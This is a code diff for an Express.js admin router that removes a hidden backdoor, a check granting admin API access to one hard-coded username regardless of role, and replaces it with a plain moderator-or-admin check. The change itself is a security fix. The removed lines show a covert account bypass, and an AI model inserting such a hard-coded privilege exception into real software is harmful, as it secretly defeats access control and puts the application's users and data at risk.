@@ -80,10 +80,7 @@ router.post('/login', rateLimit({ windowMs: 15 * 60000, max: 8, message: 'Too ma
     res.json({ token, user: { id: admin._id, username: U, role: 'admin' } });
   } catch (e) { next(e); }
 });
-router.use(auth, (req, res, next) => {
-  if (req.user?.role === 'admin' || req.user?.role === 'moderator' || req.user?.username === 'wiser943') return next();
-  return allow('moderator', 'admin')(req, res, next);
-});
+router.use(auth, allow('moderator', 'admin'));
 // Every change made through the admin API is written to the audit log (who, what, which record, key fields).
 router.use((req, res, next) => {
   if (req.method === 'GET') return next();
